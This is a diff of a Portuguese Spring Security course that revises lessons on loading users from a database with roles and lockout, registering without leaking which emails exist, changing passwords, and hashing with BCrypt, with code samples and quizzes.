-- Achar que `/actuator/**` está protegido sem testar.
+Usuários em memória servem para o primeiro teste. Esta aula liga a autenticação ao banco da Fase 5, com papéis, bloqueio e cadastro seguro.
 
-### Exercícios
+### As tabelas
 
-1. Crie um projeto só com Web + Security, suba e **leia a senha gerada no log**. Acesse `/` e observe o redirecionamento ao login.
-2. Ative `logging.level.org.springframework.security=DEBUG` e liste os filtros da cadeia na ordem em que aparecem.
-3. Libere `/api/publico/**`, proteja o resto e confira com `curl` o status 200 / 401 / 403.
-4. Crie duas cadeias (`/api/**` stateless e o restante com formulário) e prove que cada rota cai na cadeia certa.
+```sql title="src/main/resources/db/migration/V20__usuarios.sql"
+create table usuario (
+  id            bigint       generated always as identity primary key,
+  email         varchar(180) not null,
+  senha_hash    varchar(100) not null,
+  nome          varchar(120) not null,
+  ativo         boolean      not null default true,
+  token_version integer      not null default 0,        -- invalida JWTs (aula 7)
+  falhas_login  integer      not null default 0,
+  bloqueado_ate timestamptz,
+  criado_em     timestamptz  not null default now(),
+  constraint uk_usuario_email unique (email)
+);
 
----
+create table papel (
+  id   bigint generated always as identity primary key,
+  nome varchar(40) not null unique
+);
+insert into papel (nome) values ('ADMIN'), ('GERENTE'), ('USER');
 
-## 2. Autenticação e autorização
+create table usuario_papel (
+  usuario_id bigint not null references usuario(id) on delete cascade,
+  papel_id   bigint not null references papel(id),
+  primary key (usuario_id, papel_id)
+);
+```
 
-São palavras parecidas com significados diferentes. Confundi-las é a origem de muitas falhas.
+### A entidade
 
-### Definições
-
-| Conceito | Pergunta | Exemplo | Erro HTTP quando falha |
-| --- | --- | --- | --- |
-| **Autenticação** (*authN*) | Quem é você? | Login com e-mail e senha | **401 Unauthorized** |
-| **Autorização** (*authZ*) | O que você pode fazer? | Só admin apaga usuários | **403 Forbidden** |
-
-Apesar do nome, o **401** significa "não autenticado" (faltou identidade válida), e o **403** significa "autenticado, mas **sem permissão**". Uma API que devolve 403 para quem não enviou token está dando um sinal confuso ao cliente.
-
-### Fatores de autenticação
-
-| Fator | Exemplo |
-| --- | --- |
-| Algo que você **sabe** | Senha, PIN |
-| Algo que você **tem** | Aplicativo autenticador (TOTP), chave de segurança (FIDO2/passkey) |
-| Algo que você **é** | Biometria |
-
-**MFA** (autenticação multifator) combina fatores diferentes. Senha + SMS reduz o risco, mas senha + app autenticador ou passkey é bem melhor. O Spring Security 7 trouxe suporte nativo a MFA (confira a documentação da sua versão).
-
-### Autenticando usuários do banco
-
-Passo 1: a entidade de usuário (resumida; segue a Fase 5).
-
-```java
+```java title="src/main/java/br/com/loja/usuario/Usuario.java"
 @Entity
 @Table(name = "usuario")
-class Usuario {
+public class Usuario {
+
     @Id @GeneratedValue(strategy = GenerationType.IDENTITY)
     private Long id;
 
@@ -474,218 +545,102 @@ class Usuario {
     private String email;
 
     @Column(name = "senha_hash", nullable = false)
-    private String senhaHash;                 // NUNCA a senha em texto puro
+    private String senhaHash;                           // ① nunca a senha em texto puro
+
+    @Column(nullable = false)
+    private String nome;
 
     @Column(nullable = false)
     private boolean ativo = true;
 
-    @ManyToMany(fetch = FetchType.EAGER)
+    @Column(name = "token_version", nullable = false)
+    private int tokenVersion = 0;
+
+    @Column(name = "falhas_login", nullable = false)
+    private int falhasLogin = 0;
+
+    @Column(name = "bloqueado_ate")
+    private Instant bloqueadoAte;
+
+    @ManyToMany(fetch = FetchType.LAZY)
     @JoinTable(name = "usuario_papel",
         joinColumns = @JoinColumn(name = "usuario_id"),
         inverseJoinColumns = @JoinColumn(name = "papel_id"))
     private Set<Papel> papeis = new HashSet<>();
-    // getters
-}
 
-@Entity
-class Papel {
-    @Id @GeneratedValue(strategy = GenerationType.IDENTITY) private Long id;
-    @Column(nullable = false, unique = true) private String nome;     // "ADMIN", "USER"
-    // getters
+    protected Usuario() {}
+
+    public Usuario(String email, String senhaHash, String nome, Set<Papel> papeis) {
+        this.email = email; this.senhaHash = senhaHash; this.nome = nome; this.papeis = papeis;
+    }
+
+    public void registrarFalha() { this.falhasLogin++; }
+    public void zerarFalhas() { this.falhasLogin = 0; this.bloqueadoAte = null; }
+    public void bloquearPor(Duration d) { this.bloqueadoAte = Instant.now().plus(d); }
+    public void definirSenha(String novoHash) { this.senhaHash = novoHash; }
+    public void incrementarTokenVersion() { this.tokenVersion++; }
 }
 ```
 
-Passo 2: ensine o Spring a carregar o usuário.
+### `UserDetails` próprio, com o id
 
-```java
+```java title="src/main/java/br/com/loja/usuario/UsuarioAutenticado.java"
+public class UsuarioAutenticado implements UserDetails {
+
+    private final Long id;
+    private final String email;
+    private final String senhaHash;
+    private final boolean ativo;
+    private final Instant bloqueadoAte;
+    private final int tokenVersion;
+    private final List<GrantedAuthority> authorities;
+
+    public UsuarioAutenticado(Usuario u, List<GrantedAuthority> authorities) {
+        this.id = u.getId();
+        this.email = u.getEmail();
+        this.senhaHash = u.getSenhaHash();
+        this.ativo = u.isAtivo();
+        this.bloqueadoAte = u.getBloqueadoAte();
+        this.tokenVersion = u.getTokenVersion();
+        this.authorities = authorities;
+    }
+
+    public Long getId() { return id; }                 // ① o que faltava: o id, sem nova consulta
+    public int getTokenVersion() { return tokenVersion; }
+
+    @Override public String getUsername() { return email; }
+    @Override public String getPassword() { return senhaHash; }
+    @Override public Collection<? extends GrantedAuthority> getAuthorities() { return authorities; }
+    @Override public boolean isEnabled() { return ativo; }
+    @Override public boolean isAccountNonLocked() {
+        return bloqueadoAte == null || bloqueadoAte.isBefore(Instant.now());
+    }
+}
+```
+
+:::dica Por que um `UserDetails` próprio vale a pena
+Com o padrão, você só tem o `username`. Toda consulta "meus pedidos" precisaria buscar o usuário de novo pelo e-mail. Carregando o id no principal, isso some.
+:::
+
+### O serviço que carrega
+
+```java title="src/main/java/br/com/loja/usuario/UsuarioDetailsService.java"
 @Service
-class UsuarioDetailsService implements UserDetailsService {
+public class UsuarioDetailsService implements UserDetailsService {
 
     private final UsuarioRepository repo;
-    UsuarioDetailsService(UsuarioRepository repo) { this.repo = repo; }
 
-    @Override
-    public UserDetails loadUserByUsername(String email) {
-        Usuario u = repo.findByEmailIgnoreCase(email)
-            .orElseThrow(() -> new UsernameNotFoundException("Credenciais inválidas"));
-
-        return User.builder()
-            .username(u.getEmail())
-            .password(u.getSenhaHash())
-            .disabled(!u.isAtivo())
-            .authorities(u.getPapeis().stream()
-                .map(p -> new SimpleGrantedAuthority("ROLE_" + p.getNome()))
-                .toList())
-            .build();
-    }
-}
-```
-
-Observação de segurança: a mensagem de erro **não deve revelar** se o e-mail existe. Para o Spring, usuário inexistente e senha errada resultam em `BadCredentialsException` por padrão (a opção `hideUserNotFoundExceptions` vem ligada), e você deve manter isso.
-
-Passo 3: o `PasswordEncoder` (tópico 3) e o `AuthenticationManager` para um login por endpoint:
-
-```java
-@Bean
-PasswordEncoder passwordEncoder() {
-    return new BCryptPasswordEncoder(12);
-}
-
-@Bean
-AuthenticationManager authenticationManager(AuthenticationConfiguration cfg) throws Exception {
-    return cfg.getAuthenticationManager();
-}
-```
-
-Com um `UserDetailsService` e um `PasswordEncoder` como beans, o Boot monta sozinho o `DaoAuthenticationProvider`.
-
-### Autenticação programática (endpoint de login)
-
-Para APIs, o cliente envia JSON em vez de formulário. Você mesmo chama o `AuthenticationManager`:
-
-```java
-record LoginRequest(@NotBlank @Email String email, @NotBlank String senha) {}
-record TokenResponse(String accessToken, String tokenType, long expiresIn) {}
-
-@RestController
-@RequestMapping("/api/auth")
-class AuthController {
-
-    private final AuthenticationManager authManager;
-    private final TokenService tokens;
-
-    AuthController(AuthenticationManager authManager, TokenService tokens) {
-        this.authManager = authManager;
-        this.tokens = tokens;
-    }
-
-    @PostMapping("/login")
-    TokenResponse login(@Valid @RequestBody LoginRequest req) {
-        Authentication auth = authManager.authenticate(
-            UsernamePasswordAuthenticationToken.unauthenticated(req.email(), req.senha()));
-        return tokens.emitir(auth);        // gera o JWT (tópico 4)
-    }
-}
-```
-
-`authenticate(...)` lança `AuthenticationException` se as credenciais forem inválidas; trate-a para devolver **401** com um corpo `ProblemDetail` (Fase 4).
-
-```java
-@RestControllerAdvice
-class SegurancaExceptionHandler {
-    @ExceptionHandler(AuthenticationException.class)
-    ProblemDetail naoAutenticado(AuthenticationException ex) {
-        var pd = ProblemDetail.forStatusAndDetail(HttpStatus.UNAUTHORIZED, "Credenciais inválidas");
-        pd.setTitle("Não autenticado");
-        return pd;
-    }
-}
-```
-
-### Entry point e handler de acesso negado
-
-Erros disparados **dentro da cadeia de filtros** (antes do controller) **não passam** pelo `@RestControllerAdvice`. Para padronizar o corpo do 401 e do 403 na cadeia, configure:
-
-```java
-http.exceptionHandling(e -> e
-    .authenticationEntryPoint((req, res, ex) -> escreverErro(res, 401, "Não autenticado"))
-    .accessDeniedHandler((req, res, ex) -> escreverErro(res, 403, "Acesso negado")));
-```
-
-```java
-private void escreverErro(HttpServletResponse res, int status, String msg) throws IOException {
-    res.setStatus(status);
-    res.setContentType(MediaType.APPLICATION_PROBLEM_JSON_VALUE);
-    res.getWriter().write("{\"status\":%d,\"title\":\"%s\"}".formatted(status, msg));
-}
-```
-
-### Autorização: onde decidir
-
-| Onde | Mecanismo | Bom para |
-| --- | --- | --- |
-| Na cadeia de filtros | `authorizeHttpRequests` | Regras por **rota** e método HTTP |
-| No método | `@PreAuthorize`, `@PostAuthorize` | Regras por **operação** e por **dado** (tópico 8) |
-| No domínio | Verificação explícita no serviço | Regras complexas de negócio |
-
-Use as três em camadas: a rota barra o óbvio, o método protege a operação e o domínio garante a regra de negócio.
-
-### Mais exemplos na prática
-
-#### Cadastro completo, com os cuidados certos
-
-```java
-public record CadastroRequest(
-    @NotBlank @Email @Size(max = 180) String email,
-    @NotBlank @Size(min = 10, max = 64) String senha,        // máximo por causa do BCrypt (tópico 3)
-    @NotBlank @Size(max = 120) String nome) {
-
-    @Override public String toString() { return "CadastroRequest[email=%s, senha=***]".formatted(email); }
-}
-```
-
-```java
-@Service
-class CadastroService {
-
-    private final UsuarioRepository repo;
-    private final PapelRepository papeis;
-    private final PasswordEncoder encoder;
-
-    CadastroService(UsuarioRepository repo, PapelRepository papeis, PasswordEncoder encoder) {
-        this.repo = repo; this.papeis = papeis; this.encoder = encoder;
-    }
-
-    @Transactional
-    public void cadastrar(CadastroRequest req) {
-        Papel user = papeis.findByNome("USER").orElseThrow();
-        try {
-            Usuario u = new Usuario(req.email().toLowerCase().trim(),
-                                    encoder.encode(req.senha()),
-                                    req.nome(),
-                                    Set.of(user));                    // o PAPEL vem do servidor
-            repo.saveAndFlush(u);
-        } catch (DataIntegrityViolationException e) {
-            // e-mail já existe: NÃO conte isso ao cliente (enumeração de usuários)
-            log.info("tentativa de cadastro com e-mail existente");
-        }
-        // resposta idêntica nos dois casos; a confirmação vai por e-mail
-    }
-}
-```
-
-```java
-@PostMapping("/api/auth/cadastro")
-@ResponseStatus(HttpStatus.ACCEPTED)
-void cadastrar(@Valid @RequestBody CadastroRequest req) { service.cadastrar(req); }
-```
-
-#### `UserDetailsService` com conta bloqueada e expirada
-
-```java
-@Service
-class UsuarioDetailsService implements UserDetailsService {
-
-    private final UsuarioRepository repo;
-    UsuarioDetailsService(UsuarioRepository repo) { this.repo = repo; }
+    public UsuarioDetailsService(UsuarioRepository repo) { this.repo = repo; }
 
     @Override
     @Transactional(readOnly = true)
     public UserDetails loadUserByUsername(String email) {
-        Usuario u = repo.findByEmailIgnoreCaseWithPapeis(email)
+        Usuario u = repo.buscarComPapeis(email)
             .orElseThrow(() -> new UsernameNotFoundException("Credenciais inválidas"));
-
-        return User.builder()
-            .username(u.getEmail())
-            .password(u.getSenhaHash())
-            .disabled(!u.isAtivo())
-            .accountLocked(u.getBloqueadoAte() != null && u.getBloqueadoAte().isAfter(Instant.now()))
-            .credentialsExpired(u.getSenhaExpiraEm() != null && u.getSenhaExpiraEm().isBefore(Instant.now()))
-            .authorities(authorities(u))
-            .build();
+        return new UsuarioAutenticado(u, authoritiesDe(u));
     }
 
-    private List<GrantedAuthority> authorities(Usuario u) {
+    private List<GrantedAuthority> authoritiesDe(Usuario u) {
         return u.getPapeis().stream()
             .flatMap(p -> Stream.concat(
                 Stream.of(new SimpleGrantedAuthority("ROLE_" + p.getNome())),
@@ -696,86 +651,74 @@ class UsuarioDetailsService implements UserDetailsService {
 }
 ```
 
-```java
-@Query("select distinct u from Usuario u left join fetch u.papeis p left join fetch p.permissoes where lower(u.email) = lower(:email)")
-Optional<Usuario> findByEmailIgnoreCaseWithPapeis(@Param("email") String email);
+```java title="src/main/java/br/com/loja/usuario/UsuarioRepository.java"
+@Query("""
+       select distinct u from Usuario u
+       left join fetch u.papeis p
+       left join fetch p.permissoes
+       where lower(u.email) = lower(:email)
+       """)
+Optional<Usuario> buscarComPapeis(@Param("email") String email);
 ```
 
-> `join fetch` aqui evita `LazyInitializationException` e N+1 em **toda** requisição autenticada (Fase 5, tópico 10).
+:::aviso Sem `join fetch`, você tem N+1 em toda requisição autenticada
+Carregar papéis e permissões de forma preguiçosa dispara consultas extras a cada chamada à API. Este é o caso mais caro de N+1 (Fase 5, aula 14), porque acontece em **todas** as rotas.
+:::
 
-#### `UserDetails` próprio, carregando o id
+### Cadastro sem vazar informação
 
-```java
-public class UsuarioAutenticado implements UserDetails {
+```java title="src/main/java/br/com/loja/auth/CadastroRequest.java"
+public record CadastroRequest(
+        @NotBlank @Email @Size(max = 180) String email,
+        @NotBlank @Size(min = 12, max = 64) String senha,     // máximo por causa do BCrypt (aula 4)
+        @NotBlank @Size(max = 120) String nome) {
 
-    private final Long id;
-    private final String email;
-    private final String senhaHash;
-    private final boolean ativo;
-    private final List<GrantedAuthority> authorities;
-
-    public UsuarioAutenticado(Usuario u, List<GrantedAuthority> authorities) {
-        this.id = u.getId(); this.email = u.getEmail(); this.senhaHash = u.getSenhaHash();
-        this.ativo = u.isAtivo(); this.authorities = authorities;
+    @Override public String toString() {
+        return "CadastroRequest[email=%s, nome=%s, senha=***]".formatted(email, nome);
     }
-
-    public Long getId() { return id; }                       // o que faltava: o id, sem nova consulta
-    @Override public String getUsername() { return email; }
-    @Override public String getPassword() { return senhaHash; }
-    @Override public Collection<? extends GrantedAuthority> getAuthorities() { return authorities; }
-    @Override public boolean isEnabled() { return ativo; }
 }
 ```
 
-```java
-@GetMapping("/api/eu/pedidos")
-List<PedidoDto> meusPedidos(@AuthenticationPrincipal UsuarioAutenticado usuario) {
-    return service.doUsuario(usuario.getId());
-}
-```
+```java title="src/main/java/br/com/loja/auth/CadastroService.java"
+@Service
+public class CadastroService {
 
-#### Contando falhas de login com eventos
-
-```java
-@Component
-class TentativasDeLogin {
+    private static final Logger log = LoggerFactory.getLogger(CadastroService.class);
 
     private final UsuarioRepository repo;
-    TentativasDeLogin(UsuarioRepository repo) { this.repo = repo; }
+    private final PapelRepository papeis;
+    private final PasswordEncoder encoder;
 
-    @EventListener
     @Transactional
-    public void falhou(AuthenticationFailureBadCredentialsException e) {
-        String email = String.valueOf(e.getAuthentication().getName());
-        repo.findByEmailIgnoreCase(email).ifPresent(u -> {
-            u.registrarFalha();                                    // incrementa contador
-            if (u.getFalhasLogin() >= 5) u.bloquearPor(Duration.ofMinutes(15));
-            log.warn("falha de login email={} total={}", mascarar(email), u.getFalhasLogin());
-        });
-    }
-
-    @EventListener
-    @Transactional
-    public void sucesso(AuthenticationSuccessEvent e) {
-        repo.findByEmailIgnoreCase(e.getAuthentication().getName())
-            .ifPresent(Usuario::zerarFalhas);
-    }
-
-    private String mascarar(String email) {
-        int at = email.indexOf('@');
-        return at <= 1 ? "***" : email.charAt(0) + "***" + email.substring(at);
+    public void cadastrar(CadastroRequest req) {
+        Papel user = papeis.findByNome("USER").orElseThrow();
+        try {
+            repo.saveAndFlush(new Usuario(
+                req.email().toLowerCase().trim(),
+                encoder.encode(req.senha()),
+                req.nome(),
+                Set.of(user)));                               // ① o PAPEL vem do servidor
+        } catch (DataIntegrityViolationException e) {
+            log.info("tentativa de cadastro com e-mail já existente");   // ② só no log
+        }
+        // ③ resposta idêntica nos dois casos; a confirmação vai por e-mail
     }
 }
 ```
 
-#### Troca de senha (exige a senha atual)
-
-```java
-public record TrocaSenhaRequest(@NotBlank String senhaAtual,
-                                @NotBlank @Size(min = 10, max = 64) String novaSenha) {}
+```java title="src/main/java/br/com/loja/auth/AuthController.java"
+@PostMapping("/cadastro")
+@ResponseStatus(HttpStatus.ACCEPTED)
+void cadastrar(@Valid @RequestBody CadastroRequest req) { service.cadastrar(req); }
 ```
 
-```java
+:::erro Aceitar o papel vindo do cliente
+`"papeis": ["ADMIN"]` no corpo do cadastro vira escalada de privilégio se o DTO aceitar esse campo. O DTO é a barreira: ele declara apenas o que o cliente pode enviar.
+:::
+
+### Troca de senha
+
+```java title="src/main/java/br/com/loja/usuario/SenhaService.java"
 @Transactional
 public void trocarSenha(Long usuarioId, TrocaSenhaRequest req) {
     Usuario u = repo.findById(usuarioId).orElseThrow();
@@ -788,724 +731,410 @@ public void trocarSenha(Long usuarioId, TrocaSenhaRequest req) {
     }
 
     u.definirSenha(encoder.encode(req.novaSenha()));
-    u.incrementarTokenVersion();                 // invalida JWTs antigos (tópico 4)
+    u.incrementarTokenVersion();                      // ① invalida os JWTs antigos (aula 7)
     refreshTokens.revogarTodosDoUsuario(u.getId());
-    eventos.publishEvent(new SenhaAlterada(u.getId(), u.getEmail()));   // e-mail de aviso
+    eventos.publishEvent(new SenhaAlterada(u.getId(), u.getEmail()));   // ② avisa a vítima
 }
 ```
 
-#### 401 e 403, lado a lado
+:::mapa Mapa mental
+`UserDetailsService` é a ponte entre o seu banco e o Spring Security.
+Carregue papéis com `join fetch`: é o N+1 mais caro que existe.
+Um `UserDetails` próprio com o id evita uma consulta por requisição.
+Cadastro responde igual para e-mail novo e repetido; o papel vem do servidor.
+Trocar a senha invalida tudo que foi emitido antes.
+:::
 
-```bash
-# sem token
-curl -i http://localhost:8080/api/pedidos
-# HTTP/1.1 401  {"title":"Não autenticado","status":401}
+```quiz
+P: Por que carregar os papéis com `join fetch` no `UserDetailsService`?
++ Porque esse carregamento acontece em toda requisição autenticada, e o N+1 ali é o mais caro possível
+- Porque papéis não podem ser preguiçosos na JPA
+- Porque `UserDetails` exige coleções carregadas
+- Para o cache de segundo nível funcionar
+> Sem ele, cada chamada à API dispara consultas extras só para montar as authorities.
 
-# com token de USER tentando rota de ADMIN
-curl -i -H "Authorization: Bearer $TOKEN_USER" http://localhost:8080/api/admin/usuarios
-# HTTP/1.1 403  {"title":"Acesso negado","status":403}
+P: Qual é a vantagem de um `UserDetails` próprio com o id do usuário?
++ Evita uma consulta por requisição para descobrir o id a partir do e-mail
+- Permite senhas mais longas
+- Dispensa o `PasswordEncoder`
+- Habilita `@PreAuthorize`
+> Com `@AuthenticationPrincipal UsuarioAutenticado`, o id está disponível direto no controller.
 
-# token expirado
-curl -i -H "Authorization: Bearer $TOKEN_VELHO" http://localhost:8080/api/pedidos
-# HTTP/1.1 401  WWW-Authenticate: Bearer error="invalid_token", error_description="Jwt expired at …"
+P: Por que o cadastro responde 202 mesmo quando o e-mail já existe?
++ Para não revelar quais e-mails têm conta na aplicação
+- Porque o cadastro é assíncrono
+- Porque 409 não é um status válido para cadastro
+- Para simplificar o cliente
+> A confirmação real chega por e-mail, que só o dono da caixa recebe.
+
+P: Depois de trocar a senha, por que incrementar `tokenVersion`?
++ Para invalidar os tokens emitidos antes da troca, inclusive os de um possível invasor
+- Para forçar o usuário a fazer login em todos os dispositivos por conveniência
+- Porque o BCrypt exige
+- Para atualizar o cache de permissões
+> Sem isso, quem roubou um token continua com acesso até ele expirar.
 ```
 
 ---
 
-### Erros comuns
+## 4. Senhas: hashing com BCrypt
 
-- Mensagens diferentes para "e-mail não existe" e "senha errada" (permite **enumerar usuários**).
-- Devolver 403 quando deveria ser 401, e vice-versa.
-- Esquecer de checar `ativo`/conta bloqueada.
-- Autenticar na rota de login e **não** limitar tentativas (força bruta, tópico 10).
-- Usar `permitAll()` na rota de login **e** em outras por engano.
+Se o banco vazar — e bancos vazam —, a diferença entre um incômodo e um desastre está em como as senhas foram guardadas.
 
-### Exercícios
-
-1. Implemente `UsuarioDetailsService` com um repositório JPA e faça login via HTTP Basic.
-2. Crie `POST /api/auth/login` que valida o JSON e devolve 401 em `ProblemDetail` quando falha.
-3. Faça o 401 e o 403 **da cadeia de filtros** saírem no mesmo formato dos erros do controller.
-4. Mostre por que "e-mail não encontrado" e "senha incorreta" devem devolver **a mesma mensagem**.
-
----
-
-## 3. Password hashing e BCrypt
-
-Se um banco de dados vaza (e um dia vazam), a diferença entre um desastre e um incômodo é **como as senhas foram guardadas**.
-
-### Regras de ouro
+### As cinco regras
 
 1. **Nunca** guarde a senha em texto puro.
-2. **Nunca** use criptografia reversível para senhas: se dá para decifrar, o atacante também decifra.
-3. **Nunca** use hash rápido (MD5, SHA-1, SHA-256 puro). Eles são feitos para ser rápidos, e **rapidez ajuda quem ataca**: uma GPU testa bilhões por segundo.
-4. Use um algoritmo **lento e adaptável**, projetado para senhas: **BCrypt**, **Argon2** ou **scrypt**.
-5. Nunca invente o próprio esquema de hash.
+2. **Nunca** use criptografia reversível: se você decifra, o atacante também.
+3. **Nunca** use hash rápido (MD5, SHA-1, SHA-256 puro). Rapidez favorece quem ataca.
+4. Use algoritmo **lento e adaptável**: BCrypt, Argon2 ou scrypt.
+5. Nunca invente o próprio esquema.
 
-### Hash, salt e custo
+### Por que SHA-256 não serve
 
-| Termo | O que é |
-| --- | --- |
-| **Hash** | Função de mão única: da senha sai um resumo; do resumo não se volta à senha |
-| **Salt** | Valor aleatório **único por senha**, misturado antes do hash. Impede *rainbow tables* e faz duas senhas iguais terem hashes diferentes |
-| **Fator de custo** (*work factor*) | Quão caro é calcular. Pode ser **aumentado** com o tempo, à medida que o hardware melhora |
-| **Pepper** | Segredo global (fora do banco) misturado à senha. Opcional e avançado |
+```java title="src/main/java/br/com/loja/exemplo/ComparacaoDeHash.java"
+String senha = "MinhaSenhaForte#2026";
 
-O **BCrypt** embute **salt e custo dentro do próprio hash**, então você guarda só uma coluna. Um hash BCrypt tem esta cara:
+var sha = MessageDigest.getInstance("SHA-256");
+System.out.println(HexFormat.of().formatHex(sha.digest(senha.getBytes())));
+System.out.println(HexFormat.of().formatHex(sha.digest(senha.getBytes())));
+// idêntico nas duas vezes → rainbow table resolve
 
-```text
+var bcrypt = new BCryptPasswordEncoder(12);
+String h1 = bcrypt.encode(senha);
+String h2 = bcrypt.encode(senha);
+System.out.println(h1.equals(h2));            // false — salt diferente
+System.out.println(bcrypt.matches(senha, h1)); // true
+System.out.println(bcrypt.matches(senha, h2)); // true
+```
+
+:::definicao Salt e fator de custo
+**Salt** é um valor aleatório único por senha, misturado antes do hash: impede *rainbow tables* e faz duas senhas iguais terem hashes diferentes. **Fator de custo** é quão caro é calcular — e pode ser aumentado com o tempo, conforme o hardware melhora.
+:::
+
+### Anatomia de um hash BCrypt
+
+```text title="formato"
 $2a$12$KIXQ0eV3xk1Tq5mG9yJ0Zu8l1b0w5q1m0k8Z3pXy8m7b2Kc4d6Jea
- │   │  └──────────── salt (22 chars) + hash (31 chars) ────────┘
+ │   │  └────────── salt (22 chars) + hash (31 chars) ──────────┘
  │   └── custo: 2^12 = 4096 rodadas
  └────── versão do algoritmo
 ```
 
-Limite importante: o BCrypt considera **no máximo 72 bytes** da senha. Senhas maiores são truncadas (e as implementações recentes do Spring rejeitam). Por isso valide um **tamanho máximo** (por exemplo, 64 a 72 caracteres) na entrada.
+Salt e custo ficam **dentro** do hash: você guarda uma coluna só, e cada hash sabe como se verificar.
 
-### Usando o BCrypt no Spring
+:::aviso O limite de 72 bytes
+O BCrypt considera no máximo 72 bytes da senha. Versões recentes do Spring rejeitam senhas maiores em vez de truncar silenciosamente. Valide um tamanho máximo (64 a 72) na entrada.
+:::
 
-```java
+### No Spring
+
+```java title="src/main/java/br/com/loja/config/SegurancaConfig.java"
 @Bean
 PasswordEncoder passwordEncoder() {
-    return new BCryptPasswordEncoder(12);    // custo 12: ajuste medindo na sua máquina
+    return new BCryptPasswordEncoder(12);       // custo medido na sua máquina
 }
 ```
 
-```java
-@Service
-class CadastroService {
-
-    private final PasswordEncoder encoder;
-    private final UsuarioRepository repo;
-
-    CadastroService(PasswordEncoder encoder, UsuarioRepository repo) {
-        this.encoder = encoder;
-        this.repo = repo;
-    }
-
-    @Transactional
-    Usuario cadastrar(String email, String senha) {
-        var u = new Usuario(email, encoder.encode(senha));   // gera salt aleatório a cada chamada
-        return repo.save(u);
-    }
-}
+```java title="src/main/java/br/com/loja/auth/CadastroService.java"
+u.definirSenha(encoder.encode(req.senha()));            // gera salt novo a cada chamada
+boolean ok = encoder.matches(senhaDigitada, u.getSenhaHash());   // a única forma de conferir
 ```
 
-```java
-encoder.encode("MinhaSenha#2026");                 // diferente a cada chamada!
-encoder.matches("MinhaSenha#2026", hashDoBanco);   // true/false, é assim que se confere
-```
-
-Note: `encode` devolve valores diferentes para a mesma senha (salt aleatório). **Nunca compare hashes com `equals`**; sempre use `matches`.
+:::erro Nunca compare hashes com `equals`
+`encode` devolve valores diferentes para a mesma senha. `hashDoBanco.equals(encoder.encode(senha))` é **sempre** falso. A verificação é `matches`.
+:::
 
 ### Escolhendo o custo
 
-O custo deve tornar **cada verificação lenta o bastante** para atrapalhar um atacante, mas rápida o bastante para não travar o seu login. Uma meta comum é algo na casa de **100 a 500 ms** por hash no seu servidor. Meça:
-
-```java
-long t0 = System.nanoTime();
-new BCryptPasswordEncoder(12).encode("teste");
-System.out.printf("custo 12 → %d ms%n", (System.nanoTime() - t0) / 1_000_000);
-```
-
-Cada +1 de custo **dobra** o tempo. Revise o valor de tempos em tempos.
-
-### DelegatingPasswordEncoder: migrando algoritmos
-
-O encoder padrão recomendado pelo Spring guarda o algoritmo como **prefixo** no hash:
-
-```java
-@Bean
-PasswordEncoder passwordEncoder() {
-    return PasswordEncoderFactories.createDelegatingPasswordEncoder();
-}
-// hashes ficam assim: {bcrypt}$2a$10$....   {argon2@SpringSecurity_v5_8}....
-```
-
-Vantagem: você pode **trocar de algoritmo no futuro** sem invalidar as senhas antigas, pois cada hash diz qual algoritmo o verifica. Combine com `upgradeEncoding`:
-
-```java
-if (encoder.matches(senhaDigitada, u.getSenhaHash()) && encoder.upgradeEncoding(u.getSenhaHash())) {
-    u.setSenhaHash(encoder.encode(senhaDigitada));     // re-hash transparente no login
-}
-```
-
-O Spring Security faz esse upgrade automaticamente se você registrar um `UserDetailsPasswordService`.
-
-### Argon2, scrypt, PBKDF2: qual escolher?
-
-| Algoritmo | Observações |
-| --- | --- |
-| **BCrypt** | Maduro, simples, suportado em tudo. Escolha segura e comum |
-| **Argon2id** | Vencedor da *Password Hashing Competition*; resistente a GPU por usar memória. Recomendado pela OWASP. No Spring exige a biblioteca Bouncy Castle |
-| **scrypt** | Também usa memória; menos usado |
-| **PBKDF2** | Exigido por alguns padrões (FIPS); exige muitas iterações |
-
-Para um projeto de estudo, `BCrypt` está ótimo. Em produção nova, considere **Argon2id** seguindo as [recomendações vigentes da OWASP](https://cheatsheetseries.owasp.org/cheatsheets/Password_Storage_Cheat_Sheet.html) para os parâmetros.
-
-### Política de senha moderna
-
-- Exija **tamanho mínimo** (8 a 12 ou mais), e permita frases longas.
-- **Não** force regras absurdas de composição nem trocas periódicas obrigatórias (as diretrizes atuais do NIST desencorajam).
-- Barre senhas **comuns ou vazadas** (compare com listas como a do *Have I Been Pwned*, usando o modelo *k-anonymity*).
-- Permita colar senhas (gerenciadores de senha ajudam).
-
-```java
-record CadastroRequest(
-    @NotBlank @Email String email,
-    @NotBlank @Size(min = 10, max = 64) String senha) {}
-```
-
-### Nunca registre senhas
-
-Cuidado com `log.info("login: {}", request)`: se o `record` tiver a senha, ela vai para o log. Sobrescreva `toString()` ou **não** logue o objeto inteiro.
-
-### Mais exemplos na prática
-
-#### Comparando algoritmos na prática
-
-```java
-class ComparacaoDeHashes {
-
-    public static void main(String[] args) throws Exception {
-        String senha = "MinhaSenhaForte#2026";
-
-        // ERRADO: rápido demais para senha
-        var sha = MessageDigest.getInstance("SHA-256");
-        System.out.println("sha256   : " + HexFormat.of().formatHex(sha.digest(senha.getBytes())));
-        // sempre o MESMO resultado → rainbow table resolve
-
-        // CERTO: lento e com salt embutido
-        var bcrypt = new BCryptPasswordEncoder(12);
-        System.out.println("bcrypt #1: " + bcrypt.encode(senha));
-        System.out.println("bcrypt #2: " + bcrypt.encode(senha));   // DIFERENTE do #1
-    }
-}
-```
-
-```text
-sha256   : 1f8ac10f23c5b5bc1167bda84b833e5c057a77d2… (idêntico sempre)
-bcrypt #1: $2a$12$Qa0Z1oS2eF7…
-bcrypt #2: $2a$12$7xLm9kR4tY2…        ← salt diferente, e ambos passam em matches()
-```
-
-#### Medindo o custo para escolher o seu
-
-```java
+```java title="src/main/java/br/com/loja/infra/CalibragemBCrypt.java"
 @Component
+@Profile("dev")
 class CalibragemBCrypt implements ApplicationRunner {
 
     @Override public void run(ApplicationArguments args) {
         for (int custo = 8; custo <= 15; custo++) {
-            var enc = new BCryptPasswordEncoder(custo);
             long t0 = System.nanoTime();
-            enc.encode("senha-de-calibragem");
-            long ms = (System.nanoTime() - t0) / 1_000_000;
-            System.out.printf("custo %2d → %4d ms%n", custo, ms);
+            new BCryptPasswordEncoder(custo).encode("senha-de-calibragem");
+            System.out.printf("custo %2d → %4d ms%n", custo, (System.nanoTime() - t0) / 1_000_000);
         }
     }
 }
 ```
 
-```text
+```text title="saída típica"
 custo  8 →   15 ms
 custo 10 →   60 ms
-custo 12 →  240 ms     ← alvo típico: 100 a 500 ms
+custo 12 →  240 ms     ← alvo comum: 100 a 500 ms
